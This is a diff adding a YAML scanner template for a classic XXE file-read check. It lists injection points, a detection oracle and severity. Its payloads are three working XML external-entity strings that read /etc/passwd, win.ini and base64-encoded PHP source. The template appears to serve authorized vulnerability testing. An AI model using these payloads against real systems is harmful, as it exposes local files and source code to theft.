@@ -1,0 +1,45 @@
+id: xxe-classic-file-read
+vuln_class: xxe
+title: Classic XXE file read via an external entity in an XML body
+tech_signature:
+  surface:
+  - xml
+  - upload
+  - import
+  - soap
+  - svg
+  - feed
+  - sitemap
+  - api
+  backend:
+  - xml
+  - soap
+  - java
+  - dotnet
+  - php
+  - libxml
+injection_points:
+- in: json-body
+  field: xml-document-body
+- in: multipart
+  field: file|xml|document
+payloads:
+- <?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>
+- <?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "file:///c:/windows/win.ini">]><r>&x;</r>
+- <?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "php://filter/convert.base64-encode/resource=index.php">]><r>&x;</r>
+mutations: []
+oracle:
+  type: data-exfil-match
+  signal: 'local file contents (e.g. root:x: from /etc/passwd, or base64 of a source
+    file) appear in the response where the entity was referenced'
+  detect:
+    file_contents_in_body: true
+    status_in:
+    - 200
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: XXE Injection/README.md
